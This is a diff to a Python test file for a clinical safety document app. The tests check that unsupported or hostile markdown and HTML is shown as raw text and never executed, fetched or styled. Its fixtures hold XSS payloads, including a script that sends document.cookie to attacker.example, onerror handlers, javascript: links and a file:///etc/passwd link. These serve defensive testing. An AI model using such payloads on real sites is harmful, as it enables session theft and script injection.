@@ -12,12 +12,18 @@ from app.api.tests.test_hazard_writes import VALUES as HAZARD
 from app.api.tests.test_organisations import adopt, appoint
 from app.api.tests.test_organisations import team_context as team_context
 from app.api.tests.test_safety_files import a_safety_file, make_user
-from app.safetyfiles.documents import DOCUMENTS, MAX_DEPTH, _TooComplex, render_document
+from app.safetyfiles.documents import (
+    DOCUMENTS,
+    MAX_DEPTH,
+    _TooComplex,
+    _UnrepresentedFormatting,
+    render_document,
+)
 from app.safetyfiles.models import Visibility
 from app.safetyfiles.pdf_contract import PDF_PAGES
 from app.safetyfiles.services import save_hazard
 from safety_file import Author, git
-from safety_file.render import render_hazard_log
+from safety_file.render import draws_callouts, render_hazard_log
 
 pytestmark = pytest.mark.django_db
 
@@ -145,6 +151,7 @@ def legacy_log(typed) -> str:
         mitigations=repository.mitigations(),
         name=repository.manifest.name,
         words="legacy",
+        callouts=draws_callouts(repository.site_settings_at(repository.head_sha)),
     )
 
 
@@ -368,7 +375,7 @@ def test_organisation_administration_is_not_document_authority(client, team_cont
     assert client.get(url(team_context["file"], "overview")).status_code == 404
 
 
-def test_unsafe_content_is_never_executed_fetched_or_styled(client, owner, file):
+def test_unsafe_content_is_shown_as_raw_text_never_executed_fetched_or_styled(client, owner, file):
     hostile = """# Overview
 
 <script>fetch('https://attacker.example/steal?c=' + document.cookie)</script>
@@ -393,19 +400,49 @@ def test_unsafe_content_is_never_executed_fetched_or_styled(client, owner, file)
     response = client.get(url(file, "overview"))
     assert response.status_code == 200
     document = response.json()["document"]
-    assert document["available"] is False
-    assert document["reason"] == "unsupported-formatting"
-    assert document["source"] == hostile
-    assert document["blocks"] == []
 
-    # If the surrounding format is supported, explicit resource omissions keep
-    # their placeholders/counts. Source CSS/events are never applied in either view.
+    # Turva cannot open this document in parts, so it is locked whole, and
+    # a page shows a locked part only as its raw text, never drawn.
+    assert document["available"] is True
+    nodes = list(walk(document["blocks"]))
+    raw_text = [
+        text_of(node["children"])
+        for node in nodes
+        if node["type"] == "element" and node["tag"] == "code"
+    ]
+    assert raw_text == [hostile.rstrip("\n")]
+    tags = {node["tag"] for node in nodes if node["type"] == "element"}
+    assert tags == {"pre", "code"}
+    assert not [node for node in nodes if node.get("attrs")]
+    assert not [node for node in nodes if node["type"] == "external"]
+
+
+def test_the_reader_never_executes_fetches_or_styles_unsafe_content():
+    """Turva's reader, which proves every save, keeps its own defences."""
+    hostile = """# Overview
+
+<script>fetch('https://attacker.example/steal?c=' + document.cookie)</script>
+
+<img src="https://attacker.example/pixel.png" onerror="alert(1)" alt="tracking pixel">
+
+![Supplier diagram](https://attacker.example/diagram.png)
+
+<iframe src="https://attacker.example/"></iframe>
+
+<style>body { display: none }</style>
+
+<div style="background:url(https://attacker.example/bg)" onclick="alert(2)" class="md-typeset">Styled but kept text</div>
+
+[Run me](javascript:alert(3)) [Data](data:text/html,<b>x</b>) [Local](file:///etc/passwd)
+[Protocol-relative](//attacker.example/x) [NHS guidance](https://digital.nhs.uk/services/clinical-safety)
+[Plan](clinical-risk-management-plan.md#4-risk-assessment) [Hazard file](hazards/HAZ-001-fictional.md)
+[Outside](../../../.turva/team.yaml) [Top](#overview)
+"""
     supported_format = hostile.replace(
         '<div style="background:url(https://attacker.example/bg)" onclick="alert(2)" class="md-typeset">Styled but kept text</div>',
         "<p>Styled but kept text</p>",
     )
-    commit_change(file, "docs/index.md", supported_format)
-    document = client.get(url(file, "overview")).json()["document"]
+    document = {"available": True, **render_document(supported_format, "index.md")}
     assert document["available"] is True
     assert "source" not in document
     raw = json.dumps(document)
@@ -575,13 +612,10 @@ def test_tables_admonitions_and_heading_anchors_are_structured():
 @pytest.mark.parametrize(
     "href", ["http://[broken", "https://[::1", "https://example.org\uff0fsource"]
 )
-def test_malformed_links_are_reported_without_losing_the_document(client, owner, file, href):
-    commit_change(file, "docs/index.md", f'# Overview\n\n<a href="{href}">Source evidence</a>\n')
-    client.force_login(owner)
-    response = client.get(url(file, "overview"))
-    assert response.status_code == 200
-    document = response.json()["document"]
-    assert document["available"] is True
+def test_the_reader_reports_malformed_links_without_losing_the_document(href):
+    # A page shows this part as raw text, since nobody can make raw HTML in
+    # the editor; Turva's reader, which proves every save, still reads it.
+    document = render_document(f'# Overview\n\n<a href="{href}">Source evidence</a>\n', "index.md")
     assert document["unsupported"] == 1
     assert "Source evidence" in text_of(document["blocks"])
     assert "unsupported address" in text_of(document["blocks"])
@@ -590,23 +624,17 @@ def test_malformed_links_are_reported_without_losing_the_document(client, owner,
 
 @pytest.mark.parametrize("attribute", ["start", "colspan", "rowspan"])
 @pytest.mark.parametrize("value", ["\u00b2", "1" * 5000, "0" * 5000 + "2"])
-def test_unusable_numeric_attributes_preserve_source_instead_of_inventing_numbering(
-    client, owner, file, attribute, value
+def test_the_reader_refuses_unusable_numeric_attributes_instead_of_inventing_numbering(
+    attribute, value
 ):
     source = (
         f'<ol start="{value}"><li>Recorded evidence</li></ol>'
         if attribute == "start"
         else f'<table><tr><td {attribute}="{value}">Recorded evidence</td></tr></table>'
     )
-    commit_change(file, "docs/index.md", source)
-    client.force_login(owner)
-    response = client.get(url(file, "overview"))
-    assert response.status_code == 200
-    document = response.json()["document"]
-    assert document["available"] is False
-    assert document["reason"] == "unsupported-formatting"
-    assert document["source"] == source
-    assert document["blocks"] == []
+
+    with pytest.raises(_UnrepresentedFormatting):
+        render_document(source, "index.md")
 
 
 @pytest.mark.parametrize(
@@ -625,17 +653,12 @@ def test_omitted_content_in_admonition_titles_is_counted_and_retained_as_a_place
     assert text_of(admonition["children"]) == "Body"
 
 
-def test_admonition_titles_share_the_document_node_limit(client, owner, file, monkeypatch):
+def test_admonition_titles_share_the_document_node_limit(monkeypatch):
     title = "".join("<strong>Recorded heading</strong>" for _ in range(20))
-    commit_change(file, "docs/index.md", f"<details><summary>{title}</summary>Body</details>")
     monkeypatch.setattr("app.safetyfiles.documents.MAX_NODES", 10)
-    client.force_login(owner)
-    response = client.get(url(file, "overview"))
-    assert response.status_code == 200
-    document = response.json()["document"]
-    assert document["available"] is False
-    assert document["reason"] == "too-complex"
-    assert document["blocks"] == []
+
+    with pytest.raises(_TooComplex):
+        render_document(f"<details><summary>{title}</summary>Body</details>", "index.md")
 
 
 @pytest.mark.parametrize(
@@ -659,7 +682,6 @@ def test_supported_numeric_attributes_retain_their_upper_bounds(attribute, value
         '<div class="hidden">Retired control</div>',
         '<p style="display:none">Retired control</p>',
         '<abbr title="Not approved for deployment">Approved</abbr>',
-        "<ins>Newly proposed control</ins>",
         "<ol reversed><li>Control A</li><li>Control B</li></ol>",
         '<ol><li value="5">Control five</li></ol>',
         '<table><tr><td style="text-align: center; text-decoration:line-through">Approved</td></tr></table>',
@@ -673,22 +695,54 @@ def test_supported_numeric_attributes_retain_their_upper_bounds(attribute, value
         "<p><?review Approved for deployment?></p>",
     ],
 )
-def test_unrepresented_formatting_refuses_a_misleading_view_and_keeps_exact_source(
-    client, owner, file, source
-):
+def test_unrepresented_formatting_is_shown_as_its_raw_text_never_drawn(client, owner, file, source):
     head = commit_change(file, "docs/index.md", source)
     client.force_login(owner)
     response = client.get(url(file, "overview"))
     assert response.status_code == 200
     assert response["Cache-Control"] == "private, no-store"
     document = response.json()["document"]
-    assert document["available"] is False
-    assert document["reason"] == "unsupported-formatting"
-    assert document["source"] == source
+
+    # Nobody can make raw HTML in the editor, so the part is locked, and a
+    # page shows a locked part only as its raw text, exactly as stored.
+    assert document["available"] is True
     assert document["source_commit"] == head
-    assert document["blocks"] == []
-    assert "No formatted interpretation" in document["message"]
+    assert document["blocks"] == [
+        {
+            "type": "element",
+            "tag": "pre",
+            "children": [
+                {"type": "element", "tag": "code", "children": [{"type": "text", "text": source}]}
+            ],
+        }
+    ]
     assert file.repository().head_sha == head and file.repository().is_clean
+
+    # Turva's reader, which proves every save, still refuses to draw it.
+    with pytest.raises(_UnrepresentedFormatting):
+        render_document(source, "index.md")
+
+
+def test_underlined_words_are_drawn_underlined_never_as_ordinary_text():
+    rendered = render_document("<ins>Newly proposed control</ins>", "index.md")
+    nodes = list(walk(rendered["blocks"]))
+
+    assert any(node["type"] == "element" and node["tag"] == "ins" for node in nodes)
+    assert text_of(rendered["blocks"]) == "Newly proposed control"
+    assert rendered["unsupported"] == 0
+
+
+@pytest.mark.parametrize(
+    ("marks", "tags"),
+    [(True, {"ins", "del"}), (False, set())],
+    ids=["where the site shows them", "where it does not"],
+)
+def test_the_page_draws_underline_and_strikethrough_only_where_the_site_does(marks, tags):
+    rendered = render_document("^^Checked^^ and ~~withdrawn~~.", "index.md", marks=marks)
+    drawn = {node["tag"] for node in walk(rendered["blocks"]) if node["type"] == "element"}
+
+    assert drawn - {"p"} == tags
+    assert ("^^" in text_of(rendered["blocks"])) is not marks
 
 
 @pytest.mark.parametrize("tag", ["strike", "s", "del"])
